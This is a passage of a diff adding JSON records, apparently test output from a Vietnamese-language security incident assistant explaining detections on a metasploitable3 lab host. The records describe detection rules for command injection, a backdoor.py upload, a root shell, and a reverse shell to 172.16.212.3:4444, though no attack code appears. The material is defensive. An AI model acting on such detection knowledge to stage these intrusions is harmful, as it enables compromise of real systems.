+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "WEB",
+  "incident_id": "inc_a4bad2248c44",
+  "question": "Chặn nó lại giúp tôi.",
+  "total_s": 1.08,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "action_request"
+  ],
+  "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "action_request"
+   ],
+   "attempts": 0,
+   "entities": {
+    "ip": [
+     "172.16.212.3"
+    ]
+   },
+   "question": "Chặn nó lại giúp tôi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 100.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "critical",
+    "breakdown_source": "web_compromise_chain"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "F4",
+    "F5",
+    "F6",
+    "N1",
+    "N2",
+    "P1",
+    "P10",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "P6",
+    "P7",
+    "P8",
+    "P9",
+    "flow_25daffc7348b",
+    "inc_a4bad2248c44",
+    "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+    "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+    "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+    "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+    "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+    "proc_e0525ee926525ad370ee656be6678ea9968308f9",
+    "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+    "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b",
+    "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+   ],
+   "intent_nodes": [
+    "action.request"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Upload file đáng ngờ",
+     "reason": "Lưu /tmp/uploads/backdoor.py (194 byte, sha256 b6f02902030b…); chỉ xác nhận đã lưu, chưa xác nhận đã thực thi",
+     "rule_id": "suspicious_upload",
+     "contribution": 10.0,
+     "evidence_ids": [
+      "wlog_3fe0de9c6d8a908bfe2333d7b4a11380bcdd6a1d"
+     ]
+    },
+    {
+     "label": "Command Injection",
+     "reason": "/ping: tham số đi vào shell chứa shell_and_or, shell_command_separator; kết quả thực thi: timeout",
+     "rule_id": "command_injection",
+     "contribution": 20.0,
+     "evidence_ids": [
+      "wlog_28d4bedce6c1a670e475aa62c86f97f75608a08b"
+     ]
+    },
+    {
+     "label": "Web process sinh shell/interpreter bất thường",
+     "reason": "python (PID 2906) → sh (PID 19567): dòng lệnh shell chứa ký tự nối lệnh",
+     "rule_id": "web_spawned_shell",
+     "contribution": 25.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8"
+     ]
+    },
+    {
+     "label": "Kết nối ra ngoài từ cây tiến trình (reverse shell/C2)",
+     "reason": "PID 19569 giữ socket tới 172.16.212.3:4444 (xác minh qua inode); stdin/stdout gắn vào socket (shell tương tác qua mạng)",
+     "rule_id": "outbound_connection",
+     "contribution": 30.0,
+     "evidence_ids": [
+      "flow_25daffc7348b"
+     ]
+    },
+    {
+     "label": "Thực thi với quyền root (UID 0)",
+     "reason": "PID 19567 (sh) chạy với euid 0 (root)",
+     "rule_id": "privileged_execution",
+     "contribution": 15.0,
+     "evidence_ids": [
+      "proc_665fc0e47fe9efb1ea8aef7e5153c92abddd14f8",
+      "proc_fbacf7b287a518e9c35fc63c2fdb6898ad23b10c",
+      "proc_5fd78c44e604d879d13fd606d522de3397b75c87",
+      "proc_6af15ef6f07e4d11b6c12ce22017ca99da6859cd",
+      "proc_cecd85fc094e20c0ba7fa9a5b985b44d31aa5c60",
+      "proc_407141dbcc94231d9ba1f9893d7d3e17633c3b1d",
+      "proc_e0525ee926525ad370ee656be6678ea9968308f9"
+     ]
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "web_compromise_chain",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 100.0/100, mức critical.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    },
+    {
+     "fact_id": "F10",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "chain_stage:auth_bypass"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Tôi chỉ đọc dữ liệu nên không tự chặn hay cô lập được. Địa chỉ liên quan trong sự cố này: 172.16.212.3. Để thực hiện: mở thẻ “Trợ lý ứng phó” của sự cố, chọn hành động rồi bấm xác nhận — hoặc bấm nút “Chặn IP” dưới cảnh báo trên Telegram. Hành động chỉ chạy sau khi bạn xác nhận.",
+     "intent": "action.request",
+     "source": "DETERMINISTIC",
+     "entities": {
+      "ip": [
+       "172.16.212.3"
+      ]
+     },
+     "fact_ids": [
+      "F10"
+     ],
+     "evidence_ids": [
+      "inc_a4bad2248c44"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Sự cố này là gì?",
+  "total_s": 1.09,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.what"
+  ],
+  "conclusion": "Điểm rủi ro của máy tăng đột biến — trên máy metasploitable3-ub1404. Nhiều dấu hiệu bất thường nhỏ xuất hiện cùng lúc trên máy; chưa xác định được một kiểu tấn công cụ thể. Dấu hiệu đã ghi nhận: CPU tăng vọt; có tiến trình đáng ngờ; hành vi khác thường so với mọi ngày (mô hình học máy); shell kết nối ra mạng (reverse shell). Phát hiện lúc 13:47 ngày 24/12.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.what"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Sự cố này là gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Điểm rủi ro của máy tăng đột biến — trên máy metasploitable3-ub1404. Nhiều dấu hiệu bất thường nhỏ xuất hiện cùng lúc trên máy; chưa xác định được một kiểu tấn công cụ thể. Dấu hiệu đã ghi nhận: CPU tăng vọt; có tiến trình đáng ngờ; hành vi khác thường so với mọi ngày (mô hình học máy); shell kết nối ra mạng (reverse shell). Phát hiện lúc 13:47 ngày 24/12.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "plain.what"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F2",
+     "certainty": "OBSERVED",
+     "statement": "Rule cpu_spike đóng góp +9 điểm: Critical CPU spike (100.0%).",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Rule suspicious_process đóng góp +50 điểm: Found 2 suspicious processes: sh, bash.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F4",
+     "certainty": "OBSERVED",
+     "statement": "Rule ml_behavioral_anomaly đóng góp +1.88 điểm: Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56).",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Rule builtin_linux_network_shell đóng góp +74 điểm: High-Confidence Reverse Shell.",
+     "source_type": "DETERMINISTIC",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F10",
+     "certainty": "OBSERVED",
+     "statement": "Thời gian hoạt động: lúc 06:47:36 UTC ngày 24/12/2026.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Điểm rủi ro của máy tăng đột biến — trên máy metasploitable3-ub1404. Nhiều dấu hiệu bất thường nhỏ xuất hiện cùng lúc trên máy; chưa xác định được một kiểu tấn công cụ thể.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "text": "Dấu hiệu đã ghi nhận: CPU tăng vọt; có tiến trình đáng ngờ; hành vi khác thường so với mọi ngày (mô hình học máy); shell kết nối ra mạng (reverse shell).",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F2",
+      "F3",
+      "F4",
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "text": "Phát hiện lúc 13:47 ngày 24/12.",
+     "intent": "plain.what",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F10"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Nó nguy hiểm cỡ nào?",
+  "total_s": 1.11,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.severity"
+  ],
+  "conclusion": "Mức Trung bình — điểm rủi ro 60.88/100. Vì: nhiều dấu hiệu bất thường xuất hiện cùng lúc nhưng chưa rõ là kiểu tấn công nào. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.severity"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Nó nguy hiểm cỡ nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Mức Trung bình — điểm rủi ro 60.88/100. Vì: nhiều dấu hiệu bất thường xuất hiện cùng lúc nhưng chưa rõ là kiểu tấn công nào. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "plain.severity"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F9",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Mức Trung bình — điểm rủi ro 60.88/100. Vì: nhiều dấu hiệu bất thường xuất hiện cùng lúc nhưng chưa rõ là kiểu tấn công nào.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "text": "Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F9"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Kẻ tấn công vào bằng đường nào?",
+  "total_s": 1.09,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.entry"
+  ],
+  "conclusion": "Chưa xác định được đường vào: sự cố này không lưu log web, log đăng nhập, tiến trình hay kết nối mạng nào để lần ra điểm xâm nhập.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.entry"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Kẻ tấn công vào bằng đường nào?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Chưa xác định được đường vào: sự cố này không lưu log web, log đăng nhập, tiến trình hay kết nối mạng nào để lần ra điểm xâm nhập.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "plain.entry"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Bằng chứng trong cửa sổ sự cố: 0 HTTP, 0 xác thực, 0 tiến trình, 0 kết nối mạng.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "F1",
+      "F2",
+      "F3"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Chưa xác định được đường vào: sự cố này không lưu log web, log đăng nhập, tiến trình hay kết nối mạng nào để lần ra điểm xâm nhập.",
+     "intent": "plain.entry",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F7"
+     ],
+     "evidence_ids": [
+      "F1",
+      "F2",
+      "F3"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "SPIKE",
+  "incident_id": "inc_b34491167b06",
+  "question": "Giờ tôi nên làm gì?",
+  "total_s": 1.1,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.next_steps"
+  ],
+  "conclusion": "Nên làm theo thứ tự: 1) Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân. 2) Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+  "recommendations": [
+   {
+    "text": "Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân.",
+    "requires_approval": true
+   },
+   {
+    "text": "Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.next_steps"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Giờ tôi nên làm gì?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Nên làm theo thứ tự: 1) Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân. 2) Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra. Các thao tác chặn, thu bằng chứng, cô lập nằm ở thẻ “Trợ lý ứng phó” của sự cố (hoặc nút bấm dưới cảnh báo Telegram); hành động chỉ chạy khi bạn bấm xác nhận.",
+   "model_name": null,
+   "risk_score": {
+    "value": 60.88,
+    "source": "DETECTION_ENGINE",
+    "severity": "medium",
+    "breakdown_source": "risk_assessment_service"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "F1",
+    "F2",
+    "F3",
+    "inc_b34491167b06"
+   ],
+   "intent_nodes": [
+    "plain.next_steps"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": null,
+     "reason": "Critical CPU spike (100.0%)",
+     "rule_id": "cpu_spike",
+     "contribution": 9.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Found 2 suspicious processes: sh, bash",
+     "rule_id": "suspicious_process",
+     "contribution": 50.0,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "Machine Learning behavioral anomaly detected (score=-0.252): cpu_usage spiked to 100.00 (baseline avg: 3.56)",
+     "rule_id": "ml_behavioral_anomaly",
+     "contribution": 1.88,
+     "evidence_ids": []
+    },
+    {
+     "label": null,
+     "reason": "High-Confidence Reverse Shell",
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": 74.0,
+     "evidence_ids": []
+    },
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "risk_assessment",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 60.88/100, mức medium.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    },
+    {
+     "fact_id": "F9",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân.",
+     "requires_approval": true
+    },
+    {
+     "text": "Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Telemetry tiến trình trong cửa sổ sự cố",
+    "Kết nối mạng gắn với tiến trình"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Nên làm theo thứ tự: 1) Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân. 2) Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra.",
+     "steps": [
+      "Sự cố này chưa có địa chỉ hay tiến trình cụ thể để chặn. Mở trang Sự cố xem các sự cố khác của máy metasploitable3-ub1404 cùng thời điểm để tìm nguyên nhân.",
+      "Tiếp tục theo dõi; nếu dấu hiệu lặp lại hoặc nặng thêm thì cô lập máy để kiểm tra."
+     ],
+     "intent": "plain.next_steps",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F9"
+     ],
+     "evidence_ids": [
+      "inc_b34491167b06"
+     ]
